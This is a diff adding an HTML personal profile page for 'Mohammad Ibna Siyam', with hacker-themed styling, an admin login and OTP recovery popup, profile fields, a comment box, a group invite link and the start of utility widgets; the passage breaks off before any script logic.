@@ -1,0 +1,1296 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>MOHAMMAD IBNA SIYAM - Profile</title>
+  
+  <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-database-compat.js"></script>
+  
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+  <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@400;700;900&family=Orbitron:wght@600;800;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/sweetalert2@11/dist/sweetalert2.min.css">
+
+  <style>
+    :root { --primary: #00d2ff; --accent: #008cff; --bg: #020b1a; --card-bg: rgba(4, 12, 24, 0.85); --text: #ffffff; --info-bg: rgba(6, 24, 46, 0.6); --info-border: #00a8ff; --rain-bg: linear-gradient(to bottom, #020b1a, #051937); --popup-bg: rgba(2, 11, 26, 0.95); --input-bg: rgba(0, 0, 0, 0.6); --input-color: #fff; }
+    body.light { --bg: #e8edf5; --card-bg: rgba(255, 255, 255, 0.85); --text: #1a1a2e; --info-bg: rgba(0, 140, 255, 0.05); --info-border: rgba(0, 140, 255, 0.3); --rain-bg: linear-gradient(to bottom, #c8dff0, #dce9f5); --popup-bg: rgba(240, 248, 255, 0.95); --input-bg: rgba(255, 255, 255, 0.9); --input-color: #1a1a2e; --primary: #0099cc; }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Outfit', system-ui, -apple-system, sans-serif; transition: background 0.4s, color 0.4s, border-color 0.4s; }
+    body { background-color: var(--bg); color: var(--text); display: flex; flex-direction: column; align-items: center; padding: 15px 10px 30px; min-height: 100vh; overflow-x: hidden; position: relative; }
+    .rain-canvas { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 0; pointer-events: none; background: var(--rain-bg); }
+    .top-header-icons { width: 100%; max-width: 450px; display: flex; justify-content: space-between; align-items: center; padding: 0 10px; margin-bottom: 10px; z-index: 3; position: relative; }
+    .icon-circle { width: 48px; height: 48px; border-radius: 50%; border: 2px solid var(--primary); display: flex; align-items: center; justify-content: center; color: var(--primary); font-size: 18px; background: rgba(0, 210, 255, 0.08); cursor: pointer; backdrop-filter: blur(5px); }
+    .profile-top { text-align: center; z-index: 3; position: relative; }
+    .profile-img-container { width: 130px; height: 130px; margin: 0 auto; position: relative; }
+    .profile-img { width: 100%; height: 100%; border-radius: 50%; border: 3.5px solid var(--primary); box-shadow: 0 0 25px var(--primary); object-fit: cover; }
+    .container { width: 100%; max-width: 450px; background: var(--card-bg); border: 2px solid var(--primary); border-radius: 30px; padding: 80px 18px 25px; box-shadow: 0 0 30px rgba(0, 210, 255, 0.25); position: relative; z-index: 1; margin-top: -65px; backdrop-filter: blur(10px); }
+    .profile-info-inside { text-align: center; margin-bottom: 25px; }
+    .main-title { font-size: 22px; font-weight: 900; letter-spacing: 1px; color: var(--text); margin-bottom: 10px; text-transform: uppercase; line-height: 1.2; }
+    .badge-btn { background: rgba(0, 210, 255, 0.12); border: 1.5px solid var(--primary); padding: 8px 18px; border-radius: 25px; font-size: 12px; color: var(--primary); display: inline-block; margin-bottom: 12px; font-weight: 700; }
+    .rgb-text { background: linear-gradient(45deg, #ff0000, #ff7300, #fffb00, #48ff00, #00ffd5, #002bfd, #7a00ff, #ff00c8, #ff0000); background-size: 400%; -webkit-background-clip: text; -webkit-text-fill-color: transparent; animation: rgbGlow 6s linear infinite; font-weight: bold; }
+    @keyframes rgbGlow { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
+    .rgb-box { border: 2px solid transparent !important; border-image: linear-gradient(45deg, #ff0000, #00ffd5, #7a00ff, #ff0000) 1 !important; animation: borderRotate 4s linear infinite; box-shadow: 0 0 15px rgba(0, 255, 213, 0.3); }
+    .owner-notif-wrapper { margin-bottom: 15px; margin-top: 15px; }
+    .owner-notif-title { font-size: 14px; font-weight: 900; color: var(--primary); margin-bottom: 8px; display: flex; align-items: center; gap: 8px; letter-spacing: 1px; }
+    .owner-msg-container { position: relative; border-radius: 16px; padding: 2px; background: linear-gradient(45deg, #ff0000, #ff7300, #00ffd5, #002bfd, #7a00ff, #ff00c8, #ff0000); background-size: 400%; animation: rgbGlow 5s linear infinite; }
+    .owner-msg-inner { background: var(--info-bg); border-radius: 14px; padding: 16px; text-align: center; backdrop-filter: blur(5px); }
+    .owner-msg-text { font-size: 14px; color: var(--text); font-weight: 600; line-height: 1.4; opacity: 0.95; }
+    .live-time-wrapper { margin-top: 12px; position: relative; border-radius: 18px; padding: 2px; background: linear-gradient(45deg, #ff0000, #00ffd5, #7a00ff, #ff00c8, #00ff88, #ff0000); background-size: 400%; animation: rgbGlow 5s linear infinite; box-shadow: 0 0 15px rgba(0, 210, 255, 0.25); }
+    .live-time-box { background: #020916; border-radius: 16px; padding: 12px 16px; display: flex; justify-content: space-between; align-items: center; }
+    .live-clock-section { text-align: left; }
+    .live-clock-time { font-size: 17px; font-weight: 900; color: #00d2ff; font-family: 'Orbitron', sans-serif; letter-spacing: 1.5px; text-shadow: 0 0 10px rgba(0, 210, 255, 0.6); }
+    .live-clock-date { font-size: 11px; color: #a0aec0; margin-top: 2px; font-weight: 600; letter-spacing: 0.5px; }
+    .live-temp-section { text-align: right; font-size: 16px; font-weight: 900; color: #ff0055; display: flex; align-items: center; gap: 6px; font-family: 'Orbitron', sans-serif; text-shadow: 0 0 10px rgba(255, 0, 85, 0.6); }
+    .speak-box-wrapper { margin-top: 15px; position: relative; border-radius: 18px; padding: 2px; background: linear-gradient(45deg, #ff0000, #00ffd5, #7a00ff, #ff00c8, #ff0000); background-size: 400%; animation: rgbGlow 5s linear infinite; box-shadow: 0 0 15px rgba(0, 210, 255, 0.25); }
+    .speak-box-inner { background: var(--info-bg); border-radius: 16px; padding: 16px; text-align: center; }
+    .speak-box-title { font-size: 14px; font-weight: 900; letter-spacing: 1px; margin-bottom: 12px; text-transform: uppercase; text-align: center; }
+    .section-title { font-size: 14px; font-weight: 900; color: var(--primary); margin: 25px 0 15px; display: flex; align-items: center; gap: 10px; letter-spacing: 1px; }
+    .section-title::before { content: ''; width: 4px; height: 18px; background: var(--primary); border-radius: 2px; }
+    .info-card { background: var(--info-bg); border: 1.5px solid var(--info-border); border-radius: 16px; padding: 16px; margin-bottom: 14px; transition: all 0.2s ease; }
+    .info-label { font-size: 12px; opacity: 0.7; margin-bottom: 6px; display: flex; align-items: center; gap: 8px; color: var(--text); }
+    .info-value { font-size: 15px; font-weight: 700; color: var(--text); }
+    .action-btn { width: 100%; background: linear-gradient(135deg, var(--primary), #008cff); border: none; color: #000; padding: 12px; border-radius: 25px; font-weight: 900; font-size: 13px; cursor: pointer; margin-top: 10px; box-shadow: 0 0 12px rgba(0, 210, 255, 0.4); transition: transform 0.2s cubic-bezier(0.175, 0.885, 0.32, 1.275), box-shadow 0.2s ease; }
+    .action-btn:hover { box-shadow: 0 0 20px rgba(0, 210, 255, 0.7); }
+    .action-btn:active { transform: scale(0.94); }
+    .acs-header-layout { display: flex; align-items: center; gap: 12px; margin-bottom: 12px; }
+    .acs-logo-img { width: 60px; height: 60px; border-radius: 50%; border: 2px solid #00ff88; box-shadow: 0 0 15px rgba(0, 255, 136, 0.5); flex-shrink: 0; object-fit: cover; }
+    .acs-title-text { text-align: left; }
+    .social-links { display: flex; gap: 12px; justify-content: center; margin-top: 20px; }
+    .social-icon { width: 55px; height: 42px; border-radius: 12px; display: flex; align-items: center; justify-content: center; color: white; text-decoration: none; font-size: 18px; }
+    .fb { background: linear-gradient(135deg, #1877f2, #0d5fcc); }
+    .wa { background: linear-gradient(135deg, #25d366, #1ea952); }
+    .mail { background: linear-gradient(135deg, #ea4335, #d02c1e); }
+    .counter-box { background: var(--info-bg); border: 1.5px solid var(--primary); border-radius: 16px; padding: 15px; text-align: center; margin-top: 20px; font-weight: bold; font-size: 14px; }
+    .footer-text { text-align: center; font-size: 12px; margin-top: 20px; opacity: 0.7; font-weight: bold; }
+    .page-view { display: none; }
+    .page-view.active { display: block; }
+    .back-btn { background: rgba(0, 210, 255, 0.1); color: var(--primary); border: 1.5px solid var(--primary); padding: 8px 16px; border-radius: 10px; cursor: pointer; margin-bottom: 20px; font-size: 13px; font-weight: bold; }
+    input, textarea { width: 100%; padding: 12px; margin: 8px 0 14px; border-radius: 12px; border: 1.5px solid var(--primary); background: var(--input-bg); color: var(--input-color); text-align: center; outline: none; }
+    #adminLoginPopup, #recoveryPopup { position: fixed; inset: 0; background: rgba(0, 5, 12, 0.92); z-index: 9999; display: none; align-items: center; justify-content: center; backdrop-filter: blur(15px); font-family: 'Share Tech Mono', monospace; }
+    .hacker-card { background: #030a16; padding: 30px 22px; border-radius: 20px; border: 2px solid #00ff88; text-align: center; width: 90%; max-width: 380px; box-shadow: 0 0 35px rgba(0, 255, 136, 0.3); position: relative; }
+    .rgb-title { font-size: 24px; font-weight: 900; letter-spacing: 2px; margin-bottom: 10px; text-transform: uppercase; }
+    .shake { animation: scaryShake 0.4s cubic-bezier(.36,.07,.19,.97) both; border-color: #ff0033 !important; box-shadow: 0 0 40px rgba(255, 0, 51, 0.8) !important; }
+    @keyframes scaryShake { 10%, 90% { transform: translate3d(-2px, 0, 0); } 20%, 80% { transform: translate3d(4px, 0, 0); } 30%, 50%, 70% { transform: translate3d(-6px, 0, 0); } 40%, 60% { transform: translate3d(6px, 0, 0); } }
+    .scary-error { color: #ff0033; font-size: 15px; font-weight: 900; letter-spacing: 1px; text-shadow: 0 0 10px #ff0033; margin: 10px 0; display: none; animation: pulseAlert 0.8s infinite alternate; }
+    @keyframes pulseAlert { from { opacity: 0.6; transform: scale(0.98); } to { opacity: 1; transform: scale(1.03); } }
+    .forget-btn { background: none; border: none; color: #ff0055; font-size: 12px; font-weight: bold; margin-top: 15px; cursor: pointer; text-decoration: underline; letter-spacing: 1px; display: inline-block; }
+    .question-label { font-size: 12px; color: #00ff88; text-align: left; margin-top: 10px; font-weight: bold; word-break: break-word; }
+    #adminPanel { position: fixed; inset: 0; background: var(--popup-bg); z-index: 99999; display: none; overflow-y: auto; padding: 20px; }
+    .admin-container { max-width: 500px; margin: 20px auto; background: var(--card-bg); border-radius: 20px; border: 2px solid var(--primary); padding: 20px; }
+
+    .iphone-card { background: rgba(20, 22, 30, 0.55); backdrop-filter: blur(26px) saturate(180%); -webkit-backdrop-filter: blur(26px) saturate(180%); border: 1px solid rgba(255, 255, 255, 0.22); border-radius: 28px; padding: 22px 18px; box-shadow: 0 24px 50px rgba(0, 0, 0, 0.5), inset 0 1px 0 rgba(255, 255, 255, 0.28); margin-bottom: 16px; }
+    .iphone-input { width: 100%; border: 1px solid rgba(255, 255, 255, 0.22); outline: none; background: rgba(255, 255, 255, 0.12); padding: 15px 16px; border-radius: 18px; font-size: 17px; font-weight: 700; letter-spacing: 2px; color: #fff; text-align: center; margin: 0 0 14px; }
+    .iphone-input::placeholder { color: rgba(255, 255, 255, 0.45); letter-spacing: 1px; font-weight: 500; }
+    .iphone-send-btn { width: 100%; border: none; border-radius: 18px; padding: 15px 18px; font-size: 15px; font-weight: 800; letter-spacing: 1px; color: #fff; background: linear-gradient(180deg, #1a8cff 0%, #007aff 100%); box-shadow: 0 10px 24px rgba(0, 122, 255, 0.4), inset 0 1px 0 rgba(255, 255, 255, 0.35); cursor: pointer; }
+    .iphone-send-btn:active { transform: scale(0.97); }
+    .iphone-stop-btn { width: 100%; margin-top: 10px; border: 1px solid rgba(255, 69, 58, 0.55); border-radius: 18px; padding: 13px 18px; font-size: 14px; font-weight: 800; letter-spacing: 1px; color: #ff6961; background: rgba(255, 69, 58, 0.2); backdrop-filter: blur(16px); -webkit-backdrop-filter: blur(16px); cursor: pointer; }
+    .iphone-stop-btn:active { transform: scale(0.97); }
+    .console-box { margin-top: 16px; background: rgba(0, 6, 14, 0.78); border: 1px solid rgba(255, 255, 255, 0.18); border-radius: 18px; padding: 14px; font-family: 'Share Tech Mono', monospace; font-size: 12px; color: #00ff88; min-height: 110px; max-height: 220px; overflow-y: auto; text-align: left; line-height: 1.6; }
+    .console-line { margin-bottom: 4px; word-break: break-word; }
+    .console-line.err { color: #ff6961; }
+    .console-line.warn { color: #ffd60a; }
+    .sv-view-modal { display: none; position: fixed; inset: 0; z-index: 99990; background: rgba(1, 7, 16, 0.92); backdrop-filter: blur(16px); align-items: center; justify-content: center; padding: 16px; }
+    .sv-view-modal.open { display: flex; }
+    .sv-view-card { width: 100%; max-width: 430px; background: rgba(5, 16, 32, 0.96); border: 2px solid var(--primary); border-radius: 24px; padding: 20px; box-shadow: 0 0 35px rgba(0, 210, 255, 0.35); font-family: 'Share Tech Mono', monospace; text-align: left; }
+    .sv-view-head { display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid rgba(0, 210, 255, 0.28); padding-bottom: 10px; margin-bottom: 14px; }
+    .sv-view-title { font-size: 15px; font-weight: 900; color: #00ff88; letter-spacing: 1px; }
+    .sv-view-badge { font-size: 11px; color: var(--primary); font-weight: 800; }
+    .sv-view-log { background: #010711; border: 1px solid rgba(0, 255, 136, 0.25); border-radius: 14px; padding: 12px; min-height: 140px; max-height: 260px; overflow-y: auto; color: #00ff88; font-size: 12px; line-height: 1.65; margin-bottom: 14px; }
+  
+    /* === SIYAM VIRUS ULTRA GLASS & MUSIC TOGGLE === */
+    html { scroll-behavior: smooth; -webkit-tap-highlight-color: transparent; }
+    .info-card, .action-btn, .icon-circle, .back-btn, .sv-fab-music, .sv-pill-btn {
+      transition: transform 0.24s cubic-bezier(0.22, 1, 0.36, 1), box-shadow 0.28s ease, background 0.28s ease, border-color 0.28s ease !important;
+      will-change: transform;
+    }
+    .info-card:active, .action-btn:active, .icon-circle:active, .back-btn:active, .sv-fab-music:active, .sv-pill-btn:active {
+      transform: scale(0.955) !important;
+    }
+    .sv-fab-music {
+      position: fixed; right: 16px; bottom: 18px; z-index: 9990;
+      width: 48px; height: 48px; border-radius: 50%;
+      border: 1.5px solid rgba(0, 210, 255, 0.65);
+      background: rgba(4, 14, 28, 0.78);
+      backdrop-filter: blur(22px) saturate(180%); -webkit-backdrop-filter: blur(22px) saturate(180%);
+      color: #00ffd5; font-size: 16px; cursor: pointer;
+      display: flex; align-items: center; justify-content: center;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 18px rgba(0, 210, 255, 0.35), inset 0 1px 0 rgba(255,255,255,0.22);
+    }
+    .sv-fab-music.playing {
+      border-color: #ff0055; color: #ff4f87;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.55), 0 0 22px rgba(255, 0, 85, 0.55), inset 0 1px 0 rgba(255,255,255,0.22);
+      animation: svPulseRing 1.9s infinite ease-in-out;
+    }
+    @keyframes svPulseRing {
+      0%, 100% { box-shadow: 0 12px 30px rgba(0,0,0,0.55), 0 0 16px rgba(255,0,85,0.45); }
+      50% { box-shadow: 0 12px 30px rgba(0,0,0,0.55), 0 0 30px rgba(0,210,255,0.75); }
+    }
+    .sv-glass-panel {
+      background: linear-gradient(145deg, rgba(6, 16, 34, 0.88), rgba(14, 6, 26, 0.86));
+      backdrop-filter: blur(28px) saturate(180%); -webkit-backdrop-filter: blur(28px) saturate(180%);
+      border: 1px solid rgba(0, 210, 255, 0.32);
+      border-radius: 26px; padding: 18px 15px; margin-bottom: 14px;
+      box-shadow: 0 22px 48px rgba(0, 0, 0, 0.58), inset 0 1px 0 rgba(255, 255, 255, 0.16);
+    }
+    .sv-hero-banner {
+      text-align: center; padding: 20px 14px; border-radius: 24px; margin-bottom: 14px;
+      background: radial-gradient(circle at top, rgba(255, 0, 85, 0.22), rgba(2, 11, 26, 0.92) 70%);
+      border: 1px solid rgba(255, 0, 85, 0.38);
+      box-shadow: 0 0 28px rgba(255, 0, 85, 0.18), inset 0 1px 0 rgba(255,255,255,0.14);
+    }
+    .sv-hero-title {
+      font-family: 'Orbitron', sans-serif; font-size: 21px; font-weight: 900; letter-spacing: 2.5px;
+      background: linear-gradient(90deg, #ff2a6d, #00ffd5, #00a8ff, #ff2a6d);
+      background-size: 300%; -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+      animation: rgbGlow 5s linear infinite;
+    }
+    .sv-stat-grid {
+      display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin: 12px 0 14px;
+    }
+    .sv-stat-box {
+      background: rgba(255,255,255,0.045); border: 1px solid rgba(255,255,255,0.1);
+      border-radius: 16px; padding: 10px 6px; text-align: center;
+    }
+    .sv-stat-box .k { font-size: 9px; letter-spacing: 0.7px; text-transform: uppercase; opacity: 0.65; }
+    .sv-stat-box .v { font-family: 'Orbitron', sans-serif; font-size: 16px; font-weight: 900; margin-top: 3px; color: #00ffd5; }
+    .sv-ctrl-input, .sv-ctrl-select {
+      width: 100%; padding: 11px 12px; margin: 4px 0 10px;
+      border-radius: 14px; border: 1px solid rgba(0, 210, 255, 0.35);
+      background: rgba(0, 0, 0, 0.52); color: #fff; font-size: 13px; outline: none;
+      text-align: left;
+    }
+    .sv-ctrl-input:focus, .sv-ctrl-select:focus {
+      border-color: #00ffd5; box-shadow: 0 0 12px rgba(0, 255, 213, 0.3);
+    }
+    .sv-pill-btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 6px;
+      border: 1px solid rgba(255,255,255,0.18); background: rgba(255,255,255,0.08);
+      color: #fff; padding: 7px 11px; border-radius: 12px; font-size: 11px; font-weight: 700; cursor: pointer;
+    }
+    .sv-pill-btn.primary {
+      background: linear-gradient(135deg, #00d2ff, #7a00ff); border: none; color: #fff;
+      box-shadow: 0 6px 18px rgba(0, 210, 255, 0.32);
+    }
+    .sv-pill-btn.danger {
+      background: rgba(255, 42, 109, 0.18); border-color: rgba(255, 42, 109, 0.5); color: #ff6b8f;
+    }
+    .sv-pill-btn.ok {
+      background: rgba(0, 255, 136, 0.15); border-color: rgba(0, 255, 136, 0.45); color: #5ef2ad;
+    }
+    .sv-tabs-row { display: flex; gap: 6px; margin-bottom: 12px; }
+    .sv-tab {
+      flex: 1; padding: 9px 6px; border-radius: 14px; border: 1px solid rgba(255,255,255,0.12);
+      background: rgba(255,255,255,0.04); color: #cbd5e1; font-size: 11px; font-weight: 800; cursor: pointer;
+    }
+    .sv-tab.active {
+      background: linear-gradient(135deg, rgba(0,210,255,0.28), rgba(255,0,85,0.22));
+      border-color: #00d2ff; color: #fff; box-shadow: 0 0 14px rgba(0,210,255,0.28);
+    }
+    .sv-cust-card {
+      background: rgba(255,255,255,0.04); border: 1px solid rgba(0,210,255,0.22);
+      border-radius: 18px; padding: 12px; margin-bottom: 10px; text-align: left;
+    }
+    .sv-badge {
+      display: inline-block; padding: 2px 8px; border-radius: 999px; font-size: 9px; font-weight: 800; letter-spacing: 0.5px;
+      background: rgba(0,210,255,0.16); color: #7ce8ff;
+    }
+    .sv-badge.ok { background: rgba(0,255,136,0.18); color: #67f5b3; }
+    .sv-badge.stop { background: rgba(255,42,109,0.22); color: #ff799a; }
+    .sv-badge.warn { background: rgba(255,214,10,0.18); color: #ffe05c; }
+    .sv-hidden { display: none !important; }
+    .sv-toast {
+      position: fixed; left: 50%; bottom: 78px; transform: translateX(-50%); z-index: 999999;
+      background: rgba(3, 12, 26, 0.94); border: 1px solid #00ffd5; color: #00ffd5;
+      padding: 10px 18px; border-radius: 999px; font-size: 12px; font-weight: 800;
+      box-shadow: 0 0 22px rgba(0,255,213,0.35);
+    }
+
+  </style>
+</head>
+<body>
+
+<canvas class="rain-canvas" id="rainCanvas"></canvas>
+
+<div class="top-header-icons">
+  <div class="icon-circle" onclick="openAdmin()"><i class="fas fa-crown"></i></div>
+  <div class="icon-circle" onclick="toggleTheme()"><i id="themeIcon" class="fas fa-moon"></i></div>
+</div>
+
+<div class="profile-top">
+  <div class="profile-img-container">
+    <img src="https://i.imgur.com/LwcC7pq.jpeg" alt="Profile" class="profile-img" id="displayAvatar">
+  </div>
+</div>
+
+<div id="adminLoginPopup">
+  <div class="hacker-card" id="hackerCard">
+    <button onclick="closeAdminPopup()" style="position:absolute; top:12px; right:15px; background:none; border:none; color:#00ff88; font-size:18px; cursor:pointer;"><i class="fas fa-times"></i></button>
+    
+    <div class="rgb-title rgb-text">ADMIN PANEL</div>
+    <p style="font-size: 0.75rem; color: #00ff88; opacity: 0.9; margin-bottom:15px; letter-spacing:1px; font-weight:bold;">DARK SIYAM VIRUS 791</p>
+    
+    <div class="scary-error" id="scaryError">⚠️ ACCESS DENIED! TRY AGAIN ⚠️</div>
+
+    <input type="password" id="adminPass" placeholder="Enter Access Key..." style="border-color:#00ff88; color:#00ff88; background:rgba(0,255,136,0.05);" onkeyup="if(event.key==='Enter') checkAdmin()">
+    
+    <button onclick="checkAdmin()" class="action-btn" style="background: linear-gradient(135deg, #00ff88, #008cff); color:#000;">GRANT ACCESS</button>
+    
+    <br>
+    <button onclick="openRecovery()" class="forget-btn"><i class="fas fa-key"></i> FORGOTTEN PASSWORD?</button>
+  </div>
+</div>
+
+<div id="recoveryPopup">
+  <div class="hacker-card">
+    <button onclick="closeRecovery()" style="position:absolute; top:12px; right:15px; background:none; border:none; color:#ff0055; font-size:18px; cursor:pointer;"><i class="fas fa-times"></i></button>
+    <div class="rgb-title rgb-text" style="font-size: 18px;">EMAIL OTP RECOVERY</div>
+    <p style="font-size: 0.72rem; color: #00ffd5; margin-bottom:14px;">ONLY AUTHORIZED ADMIN GMAIL RECEIVES CODE</p>
+
+    <div class="question-label">Authorized Admin Gmail:</div>
+    <input type="email" id="recEmail" placeholder="Enter admin Gmail..." style="border-color:#00d2ff; color:#00d2ff;">
+    <button onclick="sendResetOtp()" id="sendOtpBtn" class="action-btn" style="background: linear-gradient(135deg, #00d2ff, #7a00ff); color:#fff; margin-bottom:10px;">SEND 6-DIGIT CODE</button>
+
+    <div id="otpStep2" class="sv-hidden">
+      <div class="question-label">6-Digit Code from Gmail:</div>
+      <input type="text" id="recOtp" placeholder="123456" maxlength="6" style="border-color:#00ff88; color:#00ff88; letter-spacing:4px;">
+      <div class="question-label">New Password (min 6 chars):</div>
+      <input type="password" id="recNewPass" placeholder="New strong password..." style="border-color:#00ff88; color:#00ff88;">
+      <button onclick="verifyResetOtp()" class="action-btn" style="background: linear-gradient(135deg, #ff0055, #7a00ff); color:#fff;">RESET PASSWORD</button>
+    </div>
+    <div id="recMsg" style="font-size:12px; margin-top:10px; color:#ffd60a;"></div>
+  </div>
+</div>
+
+<div id="adminPanel">
+  <div class="admin-container">
+    <div style="display: flex; justify-content: space-between; align-items: center; border-bottom: 2px solid var(--primary); padding-bottom: 10px;">
+      <h3 style="color:var(--primary);"><i class="fas fa-crown"></i> Admin Panel</h3>
+      <button onclick="closeAdminPanel()" style="background: red; color: white; border: none; padding: 5px 12px; border-radius: 8px; cursor: pointer; font-weight: bold;">Close</button>
+    </div>
+    <div style="margin-top: 20px; text-align: left;">
+      <p style="margin-bottom: 15px;">Total Visitors: <span id="statVisitors" style="color:var(--primary); font-weight:bold;">0</span></p>
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Name:</label>
+      <input type="text" id="editName" value="MOHAMMAD IBNA SIYAM" placeholder="Change Name">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Badge Text:</label>
+      <input type="text" id="editBadge" value="who i am you have no idea its acs leader 🚩" placeholder="Change Badge">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Nickname:</label>
+      <input type="text" id="editNickname" value="IBNA SIYAM" placeholder="Change Nickname">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Birthday:</label>
+      <input type="text" id="editBirthday" value="21 September" placeholder="Change Birthday">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Status:</label>
+      <input type="text" id="editStatus" value="Chief Cyber Security Officer -" placeholder="Change Status">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Skills:</label>
+      <input type="text" id="editSkills" value="Html-css-java-python-Prolog-C++ -" placeholder="Change Skills">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Home Town:</label>
+      <input type="text" id="editHometown" value="Satkhira, parulia" placeholder="Change Home Town">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Current Location:</label>
+      <input type="text" id="editCurrent" value="Satkhira" placeholder="Change Current Location">
+
+      <label style="font-size:12px; color:var(--primary); font-weight:bold;">Owner Message / Notice:</label>
+      <textarea id="editOwnerMsg" rows="3" placeholder="Write Owner Message..."></textarea>
+
+      <button onclick="updateProfileAdmin()" class="action-btn">Save Profile Changes</button>
+
+      <div style="margin-top: 25px; border-top: 2px solid var(--primary); padding-top: 15px;">
+        <h4 style="color:var(--primary); margin-bottom: 10px;"><i class="fas fa-comments"></i> Public Comments List</h4>
+        <div id="adminCommentsList" style="max-height: 250px; overflow-y: auto; background: rgba(0,0,0,0.4); padding: 10px; border-radius: 12px;">
+          <p style="font-size: 12px; opacity: 0.7;">Loading comments...</p>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="container">
+
+  <audio id="bgm" loop preload="auto" style="display: none;"> 
+    <source src="https://raw.githubusercontent.com/kanazahid929/ACS-LEADER-732/refs/heads/main/WA_1787481063611.mp3" type="audio/mp3"> 
+  </audio>
+
+  <div id="main-page" class="page-view active">
+    <div class="profile-info-inside">
+      <h1 class="main-title" id="displayName">MOHAMMAD IBNA SIYAM</h1>
+      <div class="badge-btn" id="displayBadge">who i am you have no idea its acs leader 🚩</div>
+      <p class="rgb-text" style="font-size: 14px; font-style: italic;">"THE game changer leader siyam - is here !!"</p>
+    </div>
+
+    <div class="section-title">PERSONAL PROFILE</div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-user"></i> Nickname</div>
+      <div class="info-value rgb-text" id="displayNickname" style="font-size: 18px;">IBNA SIYAM</div>
+    </div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-birthday-cake"></i> Birthday</div>
+      <div class="info-value" id="displayBirthday">21 September</div>
+    </div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-briefcase"></i> Status</div>
+      <div class="info-value" id="displayStatus">Chief Cyber Security Officer -</div>
+    </div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-code"></i> Skills</div>
+      <div class="info-value" id="displaySkills">Html-css-java-python-Prolog-C++ -</div>
+    </div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-home"></i> Home Town</div>
+      <div class="info-value" id="displayHometown">Satkhira, parulia</div>
+    </div>
+
+    <div class="info-card">
+      <div class="info-label"><i class="fas fa-location-arrow"></i> Current</div>
+      <div class="info-value" id="displayCurrent">Satkhira</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="showPage('other-page')" style="cursor: pointer; text-align: center; padding: 20px;">
+      <div class="rgb-text" style="font-size: 20px; font-weight: 900; letter-spacing: 2px;">OTHER</div>
+    </div>
+
+    <div class="owner-notif-wrapper">
+      <div class="owner-notif-title"><i class="fas fa-bullhorn"></i> OWNER NOTIFICATION</div>
+      <div class="owner-msg-container">
+        <div class="owner-msg-inner">
+          <div class="owner-msg-text" id="displayOwnerMsg">WHO I AM YOU HAVE NO IDEA 🗞️</div>
+        </div>
+      </div>
+
+      <div class="live-time-wrapper">
+        <div class="live-time-box">
+          <div class="live-clock-section">
+            <div class="live-clock-time" id="bdTime">00:00:00 AM</div>
+            <div class="live-clock-date" id="bdDate">Loading Date...</div>
+          </div>
+          <div class="live-temp-section">
+            <i class="fas fa-temperature-high"></i> <span id="liveTemp">31°C</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="speak-box-wrapper">
+        <div class="speak-box-inner">
+          <div class="speak-box-title rgb-text">SPEAK DIRECTLY WITH SIYAM SIR</div>
+          <input type="text" id="visitorName" placeholder="Your Name (Required)..." style="margin-bottom: 8px;">
+          <textarea id="visitorComment" rows="3" placeholder="Write your comment or message here..."></textarea>
+          <button class="action-btn" onclick="submitVisitorComment()"><i class="fas fa-paper-plane"></i> SUBMIT</button>
+        </div>
+      </div>
+
+    </div>
+
+    <div class="section-title">ACS WORLD</div>
+
+    <div class="info-card">
+      <div class="acs-header-layout">
+        <img src="https://i.imgur.com/56AiZl6.jpeg" alt="ACS Logo" class="acs-logo-img">
+        <div class="acs-title-text">
+          <div style="font-size: 15px; font-weight: bold; color: var(--primary);">ACS CYBER HELP ZONE</div>
+          <div style="font-size: 11px; opacity: 0.7;">NEVER GIVE UP</div>
+        </div>
+      </div>
+      <p style="font-size: 12px; margin-bottom: 12px; text-align: left;">If you need any help, join the ACS Help Center. May everyone's online world be safe..</p>
+      <a href="https://m.me/j/AbYv6QQWn84E6Mg0/?send_source=gc%3Acopy_invite_link_c" target="_blank" style="text-decoration:none;">
+        <button class="action-btn"><i class="fab fa-facebook-messenger"></i> JOIN ATTACK WORLD</button>
+      </a>
+    </div>
+
+    <div class="info-card">
+      <div style="text-align: center; font-size: 14px; margin-bottom: 10px; font-weight: bold;"><i class="fas fa-download"></i> Video Downloader</div>
+      <input type="text" id="urlInput" placeholder="Paste YouTube/FB/Insta/TikTok link">
+      <button class="action-btn" onclick="handleDownload()"><i class="fas fa-download"></i> GET VIDEO LINK</button>
+      <div id="dlResult" style="margin-top:10px; text-align:center;"></div>
+    </div>
+
+    <div class="info-card">
+      <div style="text-align: center; font-size: 14px; margin-bottom: 10px; font-weight: bold; color: var(--primary);"><i class="fas fa-key"></i> Password Generator</div>
